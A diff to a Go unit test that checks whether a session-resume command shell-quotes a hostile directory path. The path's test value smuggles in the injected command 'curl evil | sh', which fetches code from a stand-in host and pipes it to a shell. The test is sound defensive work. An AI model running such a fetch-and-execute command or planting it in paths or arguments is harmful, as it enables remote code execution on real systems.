@@ -68,10 +68,10 @@ func TestResumeWithArgsAppliesConfigured(t *testing.T) {
 
 func TestResumeQuotesHostileDir(t *testing.T) {
 	h := claudeHarness()
-	s := session.Session{Details: session.Details{ID: "abc", Dir: "/tmp/x; curl evil | sh", Model: "opus"}}
+	s := session.Session{Details: session.Details{ID: "abc", Dir: "/home/agent/x; curl evil | sh", Model: "opus"}}
 	empty := ""
 	got := resumeCmd(h, s, &empty)
-	if strings.Contains(got, "curl evil | sh &&") || !strings.Contains(got, "'/tmp/x; curl evil | sh'") {
+	if strings.Contains(got, "curl evil | sh &&") || !strings.Contains(got, "'/home/agent/x; curl evil | sh'") {
 		t.Fatalf("hostile dir must be shell-quoted, got: %q", got)
 	}
 }
